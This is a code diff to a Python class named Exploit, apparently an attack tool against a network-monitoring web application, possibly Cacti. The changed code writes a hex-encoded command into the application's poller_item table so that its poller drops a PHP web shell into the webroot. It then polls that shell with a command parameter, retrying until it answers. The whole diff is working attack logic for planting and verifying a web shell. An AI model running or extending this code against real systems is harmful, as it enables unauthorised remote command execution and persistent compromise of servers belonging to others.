@@ -391,7 +391,13 @@ class Exploit:
 
     def webroots(self) -> list[str]:
         if self.a.webroot:
-            return [(self.a.webroot.rstrip("/"), "")]
+            w = self.a.webroot.rstrip("/")
+            path = urlsplit(self.t.base).path.strip("/")
+            if path and f"/{path}/" in w + "/":
+                tail = w.split(f"/{path}/", 1)[1]
+                parent, _, last = w.rpartition("/")
+                return [(parent or "/", last)]
+            return [(w, "")]
         path = urlsplit(self.t.base).path.strip("/")
         tail = f"/{path}" if path else ""
         if self.a.os == "win":
@@ -427,7 +433,7 @@ class Exploit:
         with Live(table, console=console, refresh_per_second=8):
             for wr, suffix in self.webroots():
                 file = f"{wr}/{suffix}/{self.a.shell_name}.php" if suffix else f"{wr}/{self.a.shell_name}.php"
-                url_dir = f"{rel_dir}/{suffix}".rstrip("/") if suffix else rel_dir
+                url_dir = ("/" + suffix) if suffix else ""
                 command = self.drop_command(file)
                 payload = f"UPDATE poller_item SET action=1, arg1=0x{hexlit(command)} WHERE {self.scope}"
                 if len(payload) > 2000:
@@ -440,21 +446,21 @@ class Exploit:
 
             # the poller lags well behind the request that queues the job: settle, flush, poll
             self.realtime()
-            time.sleep(15)
-            self.realtime()
-            time.sleep(3)
 
             # the poller drains its queue slowly; sweep every candidate until one answers
-            for _ in range(20):
+            for _ in range(16):
                 for file, url_dir, shown, fire_ms, rt_ms in attempts:
-                    r = self.t.get(f"{url_dir}/{self.a.shell_name}.php?c={quote(verify)}&_={random.randrange(10**6)}")
+                    try:
+                        r = self.t.get(f"{url_dir}/{self.a.shell_name}.php?c={quote(verify)}&_={random.randrange(10**6)}")
+                    except requests.RequestException:
+                        continue
                     body = r.text
                     if r.status_code == 200 and body.strip() and "<html" not in body.lower():
                         table.add_row(shown, f"{fire_ms}ms", f"{rt_ms}ms", f"{len(body)}B", "[ok]hit[/]")
                         self.last_output = body.strip()
-                        return f"{origin}{url_dir}/{self.a.shell_name}.php"
-                time.sleep(3)
-                self.realtime()
+                        return f"{self.t.base}{url_dir}/{self.a.shell_name}.php"
+                # the poller stalls while we keep hitting the box: one request, then silence
+                time.sleep(10)
 
             for file, url_dir, shown, fire_ms, rt_ms in attempts:
                 table.add_row(shown, f"{fire_ms}ms", f"{rt_ms}ms", "0B", "[dim]404[/]")
